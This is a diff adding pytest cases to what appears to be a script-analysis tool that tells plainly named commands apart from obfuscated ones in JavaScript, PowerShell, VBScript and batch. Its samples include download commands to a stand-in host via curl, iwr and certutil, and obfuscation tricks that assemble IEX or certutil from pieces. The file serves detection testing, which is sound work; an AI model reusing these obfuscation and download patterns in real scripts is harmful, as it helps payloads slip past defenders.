@@ -3,12 +3,14 @@ import gzip
 import random
 import time
 import zlib
+from pathlib import Path
 
 import pytest
 from deadduck_text import Source
 
 from deadduck.plugins.script.blobs import find
 from deadduck.plugins.script.simplify import simplify
+from tests.bench import Bench
 
 PS, JS, VBS, BAT = (f"script/{name}" for name in ("powershell", "javascript", "vbscript", "batch"))
 
@@ -155,3 +157,51 @@ def test_hostile_scripts_do_not_stall(kind: str, text: str) -> None:
 def test_a_key_that_gives_nonsense_is_not_believed() -> None:
     small = ", ".join(str(number % 60) for number in range(200))
     assert not [blob for blob in find(f"x = [{small}]; y = z ^ 32") if "XOR" in blob.encoding]
+
+
+@pytest.fixture
+def script_bench(tmp_path: Path, monkeypatch: pytest.MonkeyPatch) -> Bench:
+    return Bench(tmp_path, monkeypatch, "script")
+
+
+HIDES = "Script text was written in a way that hides its meaning"
+
+
+@pytest.mark.parametrize(
+    ("kind", "script", "claim"),
+    [
+        # From detect-libc, a library that many Node.js programs use.
+        (JS, "const command = 'getconf X || true';\nchild.exec(command, done);", "Starts another"),
+        (JS, "var tool = 'WScript.Shell'; run(tool); x.Run('calc');", "Starts another"),
+        (PS, "$site = 'https://x.example/a'\niwr $site", "Downloads something"),
+        (VBS, 'tool = "notepad.exe"\nshell.Run(tool)', "Starts another"),
+        (BAT, "set URL=https://x.example/a\ncurl -o a %URL%", "Downloads something"),
+        (BAT, "set TOOL=certutil\n%TOOL% -urlcache -f http://x.example a", "Downloads something"),
+    ],
+)
+def test_naming_a_command_is_not_hiding_it(
+    script_bench: Bench, kind: str, script: str, claim: str
+) -> None:
+    findings = script_bench.run(script.encode(), kind).findings
+    [found] = [name for name in findings if name.startswith(claim)]
+    assert "hidden" not in found
+    assert HIDES not in findings
+
+
+@pytest.mark.parametrize(
+    ("kind", "script"),
+    [
+        (JS, "// getconf\nvar a = 'get';\nvar b = 'conf x';\nchild.exec(a + b);"),
+        (JS, r"var a = '\x67etconf x'; child.exec(a);"),
+        (PS, "$a = 'I' + 'E'\n&($a + 'X') x"),
+        (PS, "$a = 'eI'.Replace('e','I') + 'EX'; &('{0}ex' -f 'i') x"),
+        (BAT, "set a=cert\nset b=util\n%a%%b% -urlcache -f http://x.example a"),
+        (BAT, "set a=cert\n%a%util -urlcache -f http://x.example a"),
+        (BAT, "rem certutil\nset a=c^ertutil\n%a% -urlcache -f http://x.example a"),
+        (BAT, "set a=Xcertutil\n%a:~1% -urlcache -f http://x.example a"),
+    ],
+)
+def test_putting_a_command_together_is_hiding_it(
+    script_bench: Bench, kind: str, script: str
+) -> None:
+    assert script_bench.run(script.encode(), kind).findings[HIDES] == "medium"
